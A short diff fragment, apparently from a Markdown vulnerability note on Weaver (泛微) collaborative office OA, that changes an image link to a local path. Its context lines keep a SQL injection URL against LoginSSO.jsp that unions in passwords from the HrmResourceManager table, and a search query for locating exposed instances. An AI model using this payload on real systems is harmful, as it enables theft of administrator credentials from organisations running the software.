@@ -16,7 +16,7 @@ app="泛微-协同办公OA"
 /upgrade/detail.jsp/login/LoginSSO.jsp?id=1%20UNION%20SELECT%20password%20as%20id%20from%20HrmResourceManager
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405241359251.png)
+![img](images/avfx8202405241359251.png)
 
 
 
